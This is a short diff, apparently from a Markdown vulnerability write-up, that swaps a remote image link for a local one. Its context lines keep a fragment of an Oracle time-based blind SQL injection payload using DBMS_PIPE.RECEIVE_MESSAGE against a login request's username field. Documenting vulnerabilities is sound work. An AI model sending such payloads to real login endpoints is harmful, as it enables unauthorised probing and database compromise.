@@ -21,4 +21,4 @@ type=LOGIN&username=1') AND 8645=DBMS_PIPE.RECEIVE_MESSAGE(CHR(110)
 ,8)--&pwd=1&vendor=
 ```
 
-![image-20240605183209800](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202406051832854.png)
+![image-20240605183209800](images/hiDVQ202406051832854.png)
